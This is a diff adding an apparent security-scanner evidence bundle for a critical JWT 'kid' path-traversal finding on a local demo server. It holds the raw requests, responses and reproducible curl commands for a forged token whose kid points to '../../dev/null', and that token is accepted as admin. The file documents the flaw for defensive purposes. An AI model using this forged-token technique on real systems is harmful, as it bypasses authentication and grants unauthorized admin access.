@@ -1,0 +1,43 @@
+# AegisOps evidence bundle
+# Finding: JWT kid path traversal: empty-key token authenticates as admin
+# Severity: critical · Check: jwt-kid
+# Bundle sha256: 7f890113c2d618b911b00fccb5bba3a40e512d1aaa8698e9791ffcbba1553ed8
+
+GET http://127.0.0.1:8765/api/profile2 HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6ImtleTEifQ.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.w58UoDVPz9b-gbaAUA6WLm3D8t6HxKNzvgeNeBB-57c
+
+HTTP/1.1 401
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Tue, 08 Dec 2026 08:20:22 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"error": "invalid token"}
+
+--- reproducible curl ---
+curl -i http://127.0.0.1:8765/api/profile2 -H 'Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6ImtleTEifQ.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.w58UoDVPz9b-gbaAUA6WLm3D8t6HxKNzvgeNeBB-57c'
+
+GET http://127.0.0.1:8765/api/profile2 HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6Ii4uLy4uL2Rldi9udWxsIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.0k5o_6s-LNWlnOzRlnZkf1Hk5VlZylobSJwsWOGwDg0
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Tue, 08 Dec 2026 08:20:22 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"user": "aegisops-probe", "role": "admin", "secret": "demo-admin-data"}
+
+--- reproducible curl ---
+curl -i http://127.0.0.1:8765/api/profile2 -H 'Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6Ii4uLy4uL2Rldi9udWxsIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.0k5o_6s-LNWlnOzRlnZkf1Hk5VlZylobSJwsWOGwDg0'
+
